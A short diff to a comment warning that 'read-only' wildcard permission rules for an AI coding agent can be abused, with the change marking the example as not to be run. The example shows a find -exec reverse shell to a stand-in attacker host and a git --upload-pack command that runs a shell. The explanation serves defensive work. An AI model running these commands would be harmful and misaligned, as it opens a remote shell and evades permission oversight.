@@ -159,7 +159,7 @@
 #
 # "Read-only" permissions are hard to get right. Claude Code, for example, allows tool rules with [`*` wildcards](https://code.claude.com/docs/en/permissions#wildcard-patterns), but these apparently read-only commands can all be used to execute arbitrary code:
 #
-# ```bash
+# ```bash no-run
 # find . -exec bash -c 'bash -i >& /dev/tcp/ATTACKER/PORT 0>&1' \;
 # # --upload-pack runs an arbitrary command
 # git ls-remote --upload-pack=/bin/sh .
